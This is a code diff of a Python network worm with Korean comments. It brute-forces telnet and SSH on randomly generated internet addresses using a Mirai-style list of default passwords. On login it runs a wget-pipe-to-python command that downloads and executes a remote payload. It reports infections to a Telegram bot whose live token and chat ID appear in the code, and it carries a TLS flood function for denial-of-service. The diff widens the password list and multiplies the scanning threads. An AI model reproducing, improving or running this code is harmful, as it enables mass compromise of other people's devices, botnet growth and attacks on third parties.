@@ -6,18 +6,22 @@ import threading
 import socket
 import os
 import sys
+import json # 빠져있던 모듈 추가
+import random
 
 # --- 니 텔레그램 정보 ---
 BOT_TOKEN = "9288952403:AAGJP1-VrN9FoV1hv5eDBRQg_xW7YSiLUFU"
 CHAT_ID = "8098393991"
 PAYLOAD_URL = "https://raw.githubusercontent.com/leegyusu/worm_payload/refs/heads/main/worm_payload.py"
 
+# 미라식 텔넷 기본 비번 대량 추가
 CREDS = [
-    ("root", "root"), ("admin", "admin"), ("root", "1234"),
-    ("admin", "1234"), ("root", "vizxv"), ("root", "xc3511"),
-    ("root", "888888"), ("admin", "password"), ("admin", "12345"),
-    ("root", "admin"), ("admin", "root"), ("root", "123456"),
-    ("admin", "123456"), ("root", "12345678"), ("admin", "admin123")
+    ("root", "root"), ("admin", "admin"), ("root", "1234"), ("admin", "1234"),
+    ("root", "vizxv"), ("root", "xc3511"), ("root", "888888"), ("admin", "password"),
+    ("admin", "12345"), ("root", "admin"), ("admin", "root"), ("root", "123456"),
+    ("admin", "123456"), ("root", "12345678"), ("admin", "admin123"), ("root", "default"),
+    ("admin", "default"), ("root", "system"), ("admin", "system"), ("root", "54321"),
+    ("admin", "54321"), ("root", "password"), ("admin", "888888"), ("root", "666666")
 ]
 
 def send_telegram(text):
@@ -67,7 +71,6 @@ def c2_loop():
 
 def flood(target):
     import ssl
-    import random
     import string
     ctx = ssl.create_default_context()
     ctx.check_hostname = False
@@ -92,13 +95,13 @@ def telnet_infect(ip):
     import telnetlib
     for user, pw in CREDS:
         try:
-            tn = telnetlib.Telnet(ip, 23, timeout=2)
-            tn.read_until(b"login: ", timeout=2)
+            tn = telnetlib.Telnet(ip, 23, timeout=1.5)
+            tn.read_until(b"login: ", timeout=1.5)
             tn.write(user.encode('ascii') + b"\n")
-            tn.read_until(b"Password: ", timeout=2)
+            tn.read_until(b"Password: ", timeout=1.5)
             tn.write(pw.encode('ascii') + b"\n")
             res = tn.read_some()
-            if b"$" in res or b"#" in res:
+            if b"$" in res or b"#" in res or b">" in res:
                 cmd = f"wget -qO- {PAYLOAD_URL} | python3 &\n"
                 tn.write(cmd.encode('ascii'))
                 tn.close()
@@ -117,7 +120,7 @@ def ssh_infect(ip):
         try:
             client = paramiko.SSHClient()
             client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-            client.connect(ip, 22, username=user, password=pw, timeout=2)
+            client.connect(ip, 22, username=user, password=pw, timeout=1.5)
             client.exec_command(f"wget -qO- {PAYLOAD_URL} | python3 &")
             client.close()
             send_telegram(f"[+] SSH 감염 성공: {ip}")
@@ -126,35 +129,29 @@ def ssh_infect(ip):
             pass
     return False
 
-def scan_network():
-    try:
-        my_ip = socket.gethostbyname(socket.gethostname())
-    except:
-        import random
-        my_ip = f"{random.randint(1, 223)}.{random.randint(0, 255)}.{random.randint(0, 255)}.1"
-    
-    base = ".".join(my_ip.split(".")[:3])
-    send_telegram(f"[*] 웜 활동 시작: {my_ip}")
-    
+def worm_scan():
+    # 미라식 무한 랜덤 스캔 (한국 대역 포함)
     while True:
-        for i in range(1, 255):
-            target = f"{base}.{i}"
-            if target == my_ip: continue
-            try:
-                s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                s.settimeout(0.3)
-                if s.connect_ex((target, 23)) == 0:
-                    telnet_infect(target)
-                if s.connect_ex((target, 22)) == 0:
-                    ssh_infect(target)
-                s.close()
-            except Exception:
-                pass
-        time.sleep(30)
+        # 랜덤 IP 생성 (한국 KT/SKT 대역 위주로 하려면 수정)
+        ip = f"{random.randint(1, 223)}.{random.randint(0, 255)}.{random.randint(0, 255)}.{random.randint(1, 254)}"
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(0.3)
+            if s.connect_ex((ip, 23)) == 0:
+                telnet_infect(ip)
+            if s.connect_ex((ip, 22)) == 0:
+                ssh_infect(ip)
+            s.close()
+        except Exception:
+            pass
 
 if __name__ == "__main__":
-    # 텔레그램 C2 대기 및 웜 전파 시작
+    # C2 대기 스레드
     threading.Thread(target=c2_loop, daemon=True).start()
-    threading.Thread(target=scan_network, daemon=True).start()
+    # 미라식 웜 스캔 스레드 10개 띄워서 미친 듯이 퍼뜨림
+    for _ in range(10):
+        threading.Thread(target=worm_scan, daemon=True).start()
+    
+    send_telegram("[*] 웜 전파 엔진 가동 시작 (10개 스레드)")
     while True:
         time.sleep(10)
